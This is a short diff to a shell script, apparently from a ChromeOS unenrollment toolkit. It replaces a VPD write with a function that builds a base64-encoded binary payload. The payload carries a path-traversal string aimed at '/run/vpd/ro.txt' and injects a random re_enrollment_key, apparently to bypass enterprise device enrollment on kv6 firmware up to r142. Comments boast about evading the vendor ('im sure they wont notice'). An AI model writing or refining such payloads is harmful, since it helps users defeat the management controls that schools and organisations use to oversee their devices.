@@ -215,14 +215,14 @@ touchdevmode() {
 	umount "${p}1"
 	echo "finished"
 }
-badsilver() {
-	colorecho "$purple" "badsilver: unenrollment for kv6 up to r142"
-	read -p "continue? [Y/n]  " badsilver
-	case "$badsilver" in
+protowrite() {
+	colorecho "$purple" "protowrite: unenrollment for kv6 up to r142"
+	read -p "continue? [Y/n]  " protowrite
+	case "$protowrite" in
 	[yY]) : ;;
 	*) sleep 0 ;;
 	esac
-	vpd -i RW_VPD -s re_enrollment_key="$(hexdump -e '1/1 "%02x"' -v -n 32 /dev/urandom)" 2>/dev/null # why tf is this quicksilver im sure they wont notice
+	printf '\x0a\x7f\x0a\x23unencrypted/../../../run/vpd/ro.txt\x10\x54\x1a\x56\x12\x54re_enrollment_key="'"$(hexdump -e '1/1 "%02x"' -v -n 32 /dev/urandom)"'"' | base64 -w0 # ggs sudoh
 	read -p "reboot? [Y/n]  " reboot
 	case "$reboot" in
 	[yY]) reboot ;;
